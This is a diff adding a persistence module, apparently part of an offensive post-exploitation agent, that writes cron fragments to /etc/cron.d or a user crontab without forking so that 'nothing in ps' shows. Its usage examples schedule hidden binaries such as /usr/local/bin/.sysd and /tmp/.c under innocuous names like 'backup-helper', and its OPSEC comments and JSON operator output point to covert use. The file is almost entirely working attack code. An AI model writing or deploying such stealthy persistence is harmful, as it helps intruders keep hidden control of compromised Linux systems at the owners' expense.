@@ -1,0 +1,93 @@
+# cron.cube - cron persistence, zero fork: write a /etc/cron.d fragment
+# (root) or a user crontab fragment. fs.write only, no crontab binary,
+# no shell - nothing in ps. The rollback companion unlinks the fragment.
+#
+# Usage:
+#   cube> runbc persist.cron name=backup-helper "line=*/30 * * * * root /usr/local/bin/.sysd"
+#   cube> runbc persist.cron name=backup-helper remove=yes
+#   cube> runbc persist.cron user=yes name=helper "@reboot /tmp/.c -n /tmp/.a"
+#
+# OPSEC: /etc/cron.d needs root, its line needs the 6th user field; the
+# user crontab fragment (<home>/.crontab.<name>) runs as the agent user.
+#
+# META name: cron
+# META desc: write/remove a cron fragment (/etc/cron.d or user crontab), zero fork
+# META platform: linux
+# META pack: persist
+# META arg: name "fragment name under /etc/cron.d (or the user crontab)" required
+# META arg: line "the cron line(s)" required
+# META arg: user "yes = write <home>/.crontab.<name> instead of /etc/cron.d" default=no choices=yes,no
+# META arg: remove "yes = delete the fragment (rollback)" default=no choices=yes,no
+
+#import types
+#import argv
+#import json
+
+lib("libc.so.6")
+extern("int unlink(const char* path)")
+
+
+def _cron_home():
+    # HOME= out of /proc/self/environ (NUL-separated), "" when absent
+    ch_b = fs.read("/proc/self/environ")
+    ch_pos = 0
+    ch_total = bytes.len(ch_b)
+    while ch_pos < ch_total:
+        ch_z = bytes.find_byte(ch_b, 0, ch_pos)
+        if ch_z < 0:
+            ch_z = ch_total
+        if ch_z > ch_pos:
+            ch_seg = enc.utf8_to_str(bytes.slice(ch_b, ch_pos, ch_z - ch_pos))
+            if text.startswith(ch_seg, "HOME="):
+                return text.replace(ch_seg, "HOME=", "")
+        ch_pos = ch_z + 1
+    return ""
+
+
+def _cron_write(path, data):
+    return fs.write(path, data)
+
+
+def main():
+    config.set("POLY", "FS", 1)
+    config.set("POLY", "FFI", 1)
+    if sys.platform() != "linux":
+        print("[cron] linux-only module (/etc/cron.d)")
+        return 1
+    cr_name = argv.get("name")
+    if cr_name == "":
+        print("usage: runbc persist.cron name=<frag> line=<cron line> [user=yes] [remove=yes]")
+        return 1
+    cr_path = "/etc/cron.d/" + cr_name
+    if argv.get_def("user", "no") == "yes":
+        cr_home = _cron_home()
+        if cr_home == "":
+            print("[cron] HOME not found in /proc/self/environ")
+            return 1
+        cr_path = cr_home + "/.crontab." + cr_name
+    if argv.get_def("remove", "no") == "yes":
+        cr_r = unlink(cr_path)
+        if istype(cr_r, types.INT):
+            if cr_r == 0:
+                print("[cron] removed: " + cr_path)
+                print("___JSON___{\"type\":\"persist_cron\",\"action\":\"remove\",\"path\":\"" + cr_path + "\"}")
+                return 0
+            print("[cron] remove failed errno=" + str(ffi.last_err()) + " (2=not installed)")
+        print("[cron] fault guard unlink")
+        return 1
+    cr_line = argv.get("line")
+    if cr_line == "":
+        print("usage: line= missing (the cron line(s) to persist)")
+        return 1
+    cr_data = enc.utf8_bytes("#\n" + cr_line + "\n")
+    cr_w = calltry(_cron_write, cr_path, cr_data)
+    if istype(cr_w, types.INT):
+        if cr_w == bytes.len(cr_data):
+            print("[cron] written: " + cr_path + " (" + str(cr_w) + " bytes)")
+            print("___JSON___{\"type\":\"persist_cron\",\"action\":\"set\",\"path\":\"" + cr_path + "\",\"name\":\"" + cr_name + "\",\"line\":\"" + json.escape(cr_line) + "\"}")
+            return 0
+    print("[cron] write failed (" + str(geterr()) + " " + sys.errstr(geterr()) + ") - /etc/cron.d needs root")
+    return 1
+
+
+main()
